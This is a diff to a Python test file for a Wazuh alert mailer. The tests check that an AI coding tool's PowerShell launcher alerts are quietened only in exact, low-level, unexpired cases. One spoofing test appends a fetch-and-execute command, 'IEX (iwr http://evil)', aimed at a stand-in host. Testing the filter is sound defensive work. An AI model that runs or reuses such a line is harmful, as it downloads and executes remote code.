@@ -175,11 +175,27 @@ with mock.patch.object(smtplib, "SMTP", FakeSMTP), mock.patch.object(ce, "load_e
 # QUIET_CLAUDE_TOOLING toggle
 tool_alert = json.loads(json.dumps(ce.SAMPLE_ALERT))
 tool_alert["rule"].update(id="100504", level=10)
-tool_alert["data"]["win"]["eventdata"]["commandLine"] = (
-    'powershell.exe -NoProfile -NonInteractive -ExecutionPolicy Bypass -Command "$__claudeCodeScript = '
-    '$env:CLAUDE_CODE_SHELL_LAUNCHER_SCRIPT; Invoke-Expression -Command $__claudeCodeScript"')
+LAUNCHER = ('"C:\\WINDOWS\\System32\\WindowsPowerShell\\v1.0\\powershell.exe"  -NoProfile -NonInteractive '
+            '-ExecutionPolicy Bypass -Command "$__claudeCodeScript = $env:CLAUDE_CODE_SHELL_LAUNCHER_SCRIPT; '
+            '$env:CLAUDE_CODE_SHELL_LAUNCHER_SCRIPT = $null; Invoke-Expression -Command $__claudeCodeScript"')
+tool_alert["data"]["win"]["eventdata"]["commandLine"] = LAUNCHER
 check(ce.is_claude_tooling(tool_alert), "Claude tooling launch is recognised")
+doubled = json.loads(json.dumps(tool_alert))
+doubled["data"]["win"]["eventdata"]["commandLine"] = LAUNCHER.replace("\\", "\\\\").replace('"', '\\"')
+check(ce.is_claude_tooling(doubled), "Claude launcher recognised with Wazuh's doubled backslashes")
 check(not ce.is_claude_tooling(ce.SAMPLE_ALERT), "ordinary alert is not treated as Claude tooling")
+spoof = json.loads(json.dumps(tool_alert))
+spoof["data"]["win"]["eventdata"]["commandLine"] = LAUNCHER + " ; IEX (iwr http://evil)"
+check(not ce.is_claude_tooling(spoof), "launcher text plus extra commands is NOT quietened")
+high = json.loads(json.dumps(tool_alert))
+high["rule"].update(id="100501", level=12)
+check(not ce.is_claude_tooling(high), "level 12 / other rules are never quietened")
+sb = json.loads(json.dumps(tool_alert))
+sb["rule"].update(id="91809", level=10)
+sb["data"]["win"]["eventdata"] = {"scriptBlockText": "IEX $x; trap{exit 1};$env:PSModulePath=$PSHOME+'/Modules';$env:PATH=$PSHOME;"}
+check(not ce.is_claude_tooling(sb), "script block that only contains the wrapper text later is NOT quietened")
+check(ce.quiet_enabled({"QUIET_CLAUDE_TOOLING": str(int(__import__("time").time()) + 600)}), "quiet with future expiry is on")
+check(not ce.quiet_enabled({"QUIET_CLAUDE_TOOLING": "1600000000"}), "quiet with past expiry is off")
 with open(alert_file, "w") as fh:
     json.dump(tool_alert, fh)
 for quiet, expect_mail in (("true", False), ("false", True)):
